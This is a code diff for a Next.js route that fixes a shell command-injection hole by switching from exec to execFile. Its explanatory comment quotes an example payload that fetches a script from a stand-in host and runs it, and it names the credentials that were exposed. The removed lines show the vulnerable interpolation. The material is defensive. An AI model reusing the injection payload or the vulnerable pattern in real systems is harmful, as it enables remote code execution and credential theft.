@@ -1,27 +1,35 @@
 import { NextResponse } from 'next/server';
-import { exec as execCb } from 'child_process';
+import { execFile as execFileCb } from 'child_process';
 import { promisify } from 'util';
 import path from 'path';
 import { createClient } from '@/lib/supabase/server';
 
-const exec = promisify(execCb);
+const execFile = promisify(execFileCb);
 const GENERATOR_DIR = path.join(process.cwd(), '..', 'generator');
 
 type ChatMsg = { role: 'user' | 'ai'; text: string };
 
-// Async (not execSync) on purpose: execSync blocks Node's entire event loop
-// for the whole subprocess duration, which also blocks every OTHER request
-// this server would otherwise handle concurrently - including the
-// progress-polling GET /api/projects/[slug]/progress requests the frontend
-// relies on to show "코드를 작성하고 있어요..." etc. while this is running.
-// With execSync, those polls just queued up behind this call and only ran
-// once it finished, making the progress indicator (and the landing->split
-// transition that depends on it) effectively useless in real browser usage,
-// even though it worked fine in CLI-only testing (which never has a
-// concurrent request to block).
+// execFile, NOT exec: exec runs the command through a shell, and this used to
+// build a shell string with the user's chat message interpolated into it,
+// escaping only double quotes. Inside a double-quoted shell string `$(...)`
+// and backticks still execute, so a chat message like
+//   make me an app $(curl evil.sh | sh)
+// ran arbitrary commands on the server as whatever user owns this process -
+// i.e. full access to generator/.env (Gemini key, both Supabase connection
+// strings, the EAS token). Verified exploitable before fixing. execFile takes
+// an argv array and spawns the binary directly, so nothing in `message` is
+// ever parsed as shell syntax. The APK route already did it this way.
+//
+// Async (not the *Sync variants) on purpose: the sync ones block Node's whole
+// event loop for the subprocess duration, which also blocks every other
+// request this server would handle concurrently - including the
+// progress-polling GET /api/projects/[slug]/progress the frontend needs to
+// show "코드를 작성하고 있어요..." while this runs. Those polls used to just
+// queue up behind this call and only run once it finished, which made the
+// progress indicator (and the landing->split transition keyed off it) useless
+// in a real browser even though CLI testing never revealed it.
 async function runGeneratorScript(script: string, slug: string, message: string): Promise<Record<string, unknown>> {
-  const escaped = message.replace(/"/g, '\\"');
-  const { stdout } = await exec(`node ${script} ${slug} "${escaped}" --json`, {
+  const { stdout } = await execFile('node', [script, slug, message, '--json'], {
     cwd: GENERATOR_DIR,
     encoding: 'utf8',
     maxBuffer: 1024 * 1024 * 50,
